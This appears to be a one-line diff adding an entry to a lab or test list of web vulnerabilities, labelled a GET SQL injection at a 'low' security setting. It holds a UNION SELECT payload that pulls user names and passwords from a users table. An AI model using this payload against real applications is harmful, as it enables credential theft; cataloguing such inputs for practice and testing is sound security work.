@@ -1,0 +1,1 @@
+[V-07] GET sqli  id="' UNION SELECT user, password FROM users-- -"  (security=low)
